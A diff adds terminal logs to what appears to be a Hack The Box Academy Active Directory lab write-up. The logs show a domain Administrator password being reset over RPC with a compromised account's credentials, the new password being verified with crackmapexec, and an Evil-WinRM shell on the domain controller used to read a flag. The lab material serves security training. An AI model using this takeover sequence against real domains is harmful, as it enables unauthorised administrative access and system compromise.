@@ -1127,3 +1127,34 @@ Started: Mon Nov 30 09:38:18 2026
 Stopped: Mon Nov 30 09:38:22 2026
                                           
 ```
+
+```
+┌─[✗]─[htb-student@skills-par01]─[~]
+└──╼ $net rpc password "Administrator" "newPassword2022!" -U "INLANEFREIGHT.LOCAL"/"ct059"%"charlie1" -S "DC01"
+
+```
+
+```
+┌─[htb-student@skills-par01]─[~]
+└──╼ $crackmapexec smb 172.16.7.3 -u Administrator -p 'newPassword2022!'
+SMB         172.16.7.3      445    DC01             [*] Windows 10.0 Build 17763 x64 (name:DC01) (domain:INLANEFREIGHT.LOCAL) (signing:True) (SMBv1:False)
+SMB         172.16.7.3      445    DC01             [+] INLANEFREIGHT.LOCAL\Administrator:newPassword2022! (Pwn3d!)
+┌─[htb-student@skills-par01]─[~]
+└──╼ $evil-winrm -u Administrator -p 'newPassword2022!' -i DC01
+
+Evil-WinRM shell v3.3
+
+Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_proc() function is unimplemented on this machine
+
+Data: For more information, check Evil-WinRM Github: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+
+Info: Establishing connection to remote endpoint
+
+*Evil-WinRM* PS C:\Users\Administrator\Documents> whoami
+inlanefreight\administrator
+*Evil-WinRM* PS C:\Users\Administrator\Documents> cd c:\users\administrator\desktop
+*Evil-WinRM* PS C:\users\administrator\desktop> cat flag.txt
+acLs_f0r_th3_w1n!
+*Evil-WinRM* PS C:\users\administrator\desktop> 
+
+```
